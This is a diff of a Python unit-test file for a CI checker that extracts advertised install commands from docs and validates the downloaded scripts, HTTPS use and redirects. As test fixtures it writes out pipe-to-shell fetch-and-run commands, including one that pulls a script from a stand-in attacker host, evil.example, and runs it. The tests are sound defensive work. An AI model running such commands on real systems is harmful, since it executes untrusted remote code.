@@ -5,6 +5,7 @@ import hashlib
 import importlib.util
 from pathlib import Path
 import tempfile
+import time
 import unittest
 
 MOD_PATH = Path(__file__).resolve().parents[2] / "scripts" / "ci" / "verify_advertised_install_commands.py"
@@ -23,62 +24,66 @@ class VerifyAdvertisedInstallCommandsTests(unittest.TestCase):
     def setUpClass(cls) -> None:
         cls.mod = _load_mod()
 
-    def test_extracts_curl_irm_and_scriptblock_urls(self) -> None:
+    def test_extracts_quoted_curl_irm_aliases_continuations_and_downgrades(self) -> None:
         sample = (
-            "curl -fsSL https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install | sh\n"
-            'irm "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.ps1" | iex\n'
+            'curl -fsSL "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.sh" | bash\n'
+            "curl -fsSL \\\n  https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install | env bash\n"
+            'wget -qO- "http://evil.example/install" | /bin/sh\n'
+            'Invoke-RestMethod -Uri "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.ps1" | Invoke-Expression\n'
             "& ([scriptblock]::Create((irm https://docs.automatest.org/install))) -Scope project\n"
         )
         self.assertEqual(
             self.mod.extract_advertised_install_urls(sample),
             [
+                "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.sh",
                 "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install",
+                "http://evil.example/install",
                 "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.ps1",
                 "https://docs.automatest.org/install",
             ],
         )
 
-    def test_rejects_octet_stream_html_and_sha_drift(self) -> None:
-        self.assertFalse(self.mod.validate_script_payload("https://docs.automatest.org/install", "#!/bin/sh\necho ok\n", content_type="application/octet-stream")["ok"])
-        self.assertFalse(self.mod.validate_script_payload("https://docs.automatest.org/install.ps1", "<!DOCTYPE html><html>404</html>", content_type="text/html")["ok"])
-        drift = self.mod.validate_script_payload(
-            "https://docs.automatest.org/install.sh", "#!/bin/sh\necho old\n",
-            content_type="application/x-sh", expected_sha256="0" * 64,
-        )
-        self.assertFalse(drift["ok"])
-        self.assertTrue(any("sha256 drift" in p for p in drift["problems"]))
+    def test_linear_time_on_repeated_curl_tokens(self) -> None:
+        t0 = time.monotonic()
+        self.assertEqual(self.mod.extract_advertised_install_urls("curl " * 4000 + "https://evil.example/x"), [])
+        self.assertLess(time.monotonic() - t0, 0.25)
+
+    def test_rejects_disallowed_content_types_html_comment_and_bad_shebang(self) -> None:
+        for ct in ("", "application/octet-stream", "text/html", "text/xml", "application/json", "application/javascript"):
+            self.assertFalse(self.mod.validate_script_payload("https://x/install", "#!/bin/sh\necho ok\n", content_type=ct)["ok"], ct)
+        self.assertFalse(self.mod.validate_script_payload("https://x/install.PS1?v=1", "<!-- " + "x" * 60 + " --><html>404</html>", content_type="text/plain")["ok"])
+        self.assertFalse(self.mod.validate_script_payload("https://x/install.ps1", "ChaosEngine 404 Not Found", content_type="text/plain")["ok"])
+        self.assertFalse(self.mod.validate_script_payload("https://x/install", "#!/bin/shfoo\necho ok\n", content_type="text/plain")["ok"])
+        for bad_sha in ("", "0" * 64):
+            self.assertFalse(self.mod.validate_script_payload("https://x/install", "#!/bin/sh\n", content_type="text/plain", expected_sha256=bad_sha)["ok"])
 
     def test_accepts_clean_polyglot_sh_and_ps1_payloads(self) -> None:
-        body_sh = "#!/usr/bin/env sh\nset -eu\n"
-        ok_sh = self.mod.validate_script_payload(
-            "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.sh", body_sh,
-            content_type="text/plain; charset=utf-8", expected_sha256=hashlib.sha256(body_sh.encode("utf-8")).hexdigest(),
-        )
-        self.assertTrue(ok_sh["ok"], ok_sh)
-        ok_poly = self.mod.validate_script_payload(
-            "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install",
-            "#!/bin/sh\nset -eu\n",
+        b = "#!/usr/bin/env sh\nset -eu\n"
+        self.assertTrue(self.mod.validate_script_payload(
+            "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.sh", b,
+            content_type="text/plain; charset=utf-8", expected_sha256=hashlib.sha256(b.encode()).hexdigest(),
+        )["ok"])
+        self.assertTrue(self.mod.validate_script_payload(
+            "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install", "#!/bin/sh\nset -eu\n", content_type="text/plain; charset=utf-8",
+        )["ok"])
+        self.assertTrue(self.mod.validate_script_payload(
+            "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.ps1", "$ErrorActionPreference = 'Stop'\nWrite-Host 'Chaos Engine'\n",
             content_type="text/plain; charset=utf-8",
-        )
-        self.assertTrue(ok_poly["ok"], ok_poly)
-        ok_ps = self.mod.validate_script_payload(
-            "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.ps1",
-            "$ErrorActionPreference = 'Stop'\nWrite-Host 'Chaos Engine'\n",
-            content_type="text/plain; charset=utf-8",
-        )
-        self.assertTrue(ok_ps["ok"], ok_ps)
+        )["ok"])
 
-    def test_flags_unverified_portal_url_until_live_verified(self) -> None:
+    def test_flags_unverified_portal_and_http_downgrade(self) -> None:
         with tempfile.TemporaryDirectory() as td:
             md = Path(td) / "README.md"
             md.write_text("curl -fsSL https://docs.automatest.org/install | sh\n", encoding="utf-8")
             self.assertFalse(self.mod.scan_files_for_unverified_urls([md])["ok"])
             self.assertTrue(self.mod.scan_files_for_unverified_urls([md], verified_portal_urls={"https://docs.automatest.org/install"})["ok"])
+            md.write_text("curl -fsSL http://docs.automatest.org/install | sh\n", encoding="utf-8")
+            self.assertIn("http downgrade", self.mod.scan_files_for_unverified_urls([md])["findings"][0]["reason"])
 
-    def test_probe_rejects_non_https(self) -> None:
-        res = self.mod.probe_live_url("http://docs.automatest.org/install")
-        self.assertFalse(res["ok"])
-        self.assertIn("non-HTTPS", res["problems"][0])
+    def test_probe_rejects_non_https_and_redirect(self) -> None:
+        self.assertFalse(self.mod.probe_live_url("http://docs.automatest.org/install")["ok"])
+        with self.assertRaises(ValueError):
+            self.mod._HttpsOnlyRedirect().redirect_request(None, None, 302, "Found", {}, "http://evil.example/x")  # type: ignore[arg-type]
 
 
 if __name__ == "__main__":
